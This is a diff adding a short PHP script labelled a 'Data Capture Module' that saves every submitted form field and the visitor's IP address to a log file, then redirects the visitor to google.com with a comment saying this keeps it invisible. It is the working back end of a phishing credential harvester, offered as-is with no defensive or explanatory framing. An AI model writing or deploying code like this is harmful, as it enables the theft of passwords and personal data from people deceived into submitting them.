@@ -1,0 +1,20 @@
+<?php
+// Quantum Nexus - Data Capture Module
+$file = 'logs.txt';
+$date = date('Y-m-d H:i:s');
+
+if ($_SERVER['REQUEST_METHOD'] == 'POST') {
+    $data = "--- New Entry ($date) ---\n";
+    foreach ($_POST as $key => $value) {
+        $data .= $key . " : " . $value . "\n";
+    }
+    $data .= "IP : " . $_SERVER['REMOTE_ADDR'] . "\n\n";
+    
+    file_put_contents($file, $data, FILE_APPEND);
+    
+    // Redirect to the real site to stay invisible
+    header('Location: https://www.google.com');
+    exit();
+}
+?>
+
